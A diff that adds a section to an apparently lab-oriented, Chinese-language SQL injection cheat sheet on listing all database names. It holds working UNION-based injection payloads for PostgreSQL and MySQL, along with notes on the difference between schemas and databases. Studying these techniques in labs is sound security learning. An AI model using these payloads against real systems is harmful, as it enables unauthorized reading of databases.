@@ -64,6 +64,27 @@ Lab 5：列数 = 2，两列都是文本。测试：
 
 ---
 
+## 2.5 查所有库名（不是只查当前库）
+
+**PostgreSQL**：库名在 `pg_database.datname`（`current_database()` 只给当前库）：
+
+```sql
+' UNION SELECT string_agg(datname, ','),NULL FROM pg_database-- -
+-- 逐行显示：
+' UNION SELECT datname,NULL FROM pg_database-- -
+```
+
+注意：PG 的 `information_schema.schemata` 列的是 **schema**（如 public），不是 database；
+当前 schema 用 `current_schema()`。
+
+**MySQL**：库名就是 schema 名：
+
+```sql
+1' union select 1,group_concat(schema_name) from information_schema.schemata-- -
+```
+
+---
+
 ## 3. 查表名
 
 PG 默认 schema 是 `public`（不是 `database()`，PG 的库跟 schema 是两层）：
